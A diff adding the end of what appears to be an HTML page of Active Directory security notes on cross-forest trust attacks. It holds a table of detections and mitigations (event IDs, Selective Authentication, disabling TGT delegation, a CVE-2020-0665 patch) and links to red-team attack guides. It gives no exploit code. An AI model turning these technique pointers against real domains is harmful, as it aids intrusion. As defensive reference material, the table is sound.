+<td><strong>PAM trust</strong></td>
+<td>Logons from Shadow Principals</td>
+<td>Truly protect the bastion as Tier-0, monitor Shadow Principal membership</td>
+</tr>
+<tr>
+<td><strong>Trust account</strong></td>
+<td>Logons with the <code>TRUSTING$</code> account</td>
+<td>Selective Authentication on the trust</td>
+</tr>
+</tbody></table></div>
+<p>| <strong>Unconstrained + coercion across the forest</strong> (harmj0y) | A TGT for a DC account from another forest on an Unconstrained server | <code>netdom trust ... /EnableTGTDelegation:No</code> (off by default since the July 2019 updates – KB4490425; turned on by the <code>0x800</code> flag), <strong>Selective Authentication</strong>, disable Spooler on DCs |
+| <strong>Cross-forest AD CS</strong> | 4886/4887 with a UPN different from the requester | Review the templates on any CA trusted by other forests, strong mapping (KB5014754) |
+| <strong>Forest trust transitivity bypass</strong> | Event 4675 | The February 2020 patch (CVE-2020-0665) |</p>
+<h2 id="AD-Trusts-Cross-Forest-s30">References <a class="anchor" href="#AD-Trusts-Cross-Forest-s30" aria-label="Link to this section">#</a></h2>
+<ul>
+<li><p><a href="https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/sid-history-injection.html">HackTricks – SID-History Injection</a></p>
+</li>
+<li><p><a href="https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/external-forest-domain-oneway-inbound.html">HackTricks – External Forest Domain (One-Way)</a></p>
+</li>
+<li><p><a href="https://www.thehacker.recipes/ad/movement/trusts/">The Hacker Recipes – Trusts</a></p>
+</li>
+<li><p><a href="https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-pac/55fc19f2-55ba-4251-8a6a-103dd7c66280">Microsoft – MS-PAC SID Filtering and Claims Transformation</a></p>
+</li>
+<li><p><a href="https://learn.microsoft.com/en-us/microsoft-identity-manager/pam/privileged-identity-management-for-active-directory-domain-services">Microsoft – Privileged Access Management for AD DS (PAM / Shadow Principals)</a></p>
+</li>
+<li><p><a href="https://dirkjanm.io/active-directory-forest-trusts-part-one-how-does-sid-filtering-work/">dirkjanm – Forest trusts part 1: how does SID filtering work</a></p>
+</li>
+<li><p><a href="https://dirkjanm.io/active-directory-forest-trusts-part-two-trust-transitivity/">dirkjanm – Forest trusts part 2: trust transitivity and a trust bypass (CVE-2020-0665)</a></p>
+</li>
+<li><p><a href="https://blog.harmj0y.net/redteaming/a-guide-to-attacking-domain-trusts/">harmj0y – A Guide to Attacking Domain Trusts</a></p>
+</li>
+<li><p><a href="https://blog.harmj0y.net/redteaming/not-a-security-boundary-breaking-forest-trusts/">harmj0y – Not A Security Boundary: Breaking Forest Trusts</a></p>
+</li>
+<li><p><a href="https://www.labofapenetrationtester.com/2019/04/abusing-PAM.html">labofapenetrationtester – How NOT to use the PAM trust</a></p>
+</li>
+<li><p><a href="https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/e9a2d23c-c31e-4a6f-88a0-6646fdb51a3c">Microsoft – MS-ADTS trustAttributes</a></p>
+</li>
+<li><p><a href="https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/5aa09c90-c5db-4e97-98d0-b7cdd6bc1bfe">Microsoft – Foreign Security Principals (MS-ADTS)</a></p>
+</li>
+<li><p><a href="https://blog.deephacking.tech/en/posts/active-directory-groups/">DeepHacking – Active Directory Groups</a></p>
+</li>
+<li><p><a href="https://theitbros.com/active-directory-groups/">TheITBros – Active Directory Groups</a></p>
+</li>
+</ul>
+
+</article>
+<nav class="pager" aria-label="Previous and next note"><a rel="prev" href="AD-Domain-Persistence.html"><span>Previous</span><b dir="ltr">Domain Persistence</b></a><a rel="next" href="AD-Operational-Tips.html"><span>Next</span><b dir="ltr">Operational Tips</b></a></nav>
+</main></div>
+<dialog class="search" aria-label="Search the notes"><form method="dialog"><input type="search" autocomplete="off" spellcheck="false" placeholder="For example RBCD, DCSync or password" aria-label="Search the notes"><button>Close</button></form><p class="count" role="status"></p><ol class="results"></ol></dialog>
+<dialog class="zoom" aria-label="Enlarged image"><form method="dialog"><button>Close</button></form><div tabindex="0"><img alt=""></div></dialog>
+<script src="../assets/site.js" defer></script>
+</body>
+</html>
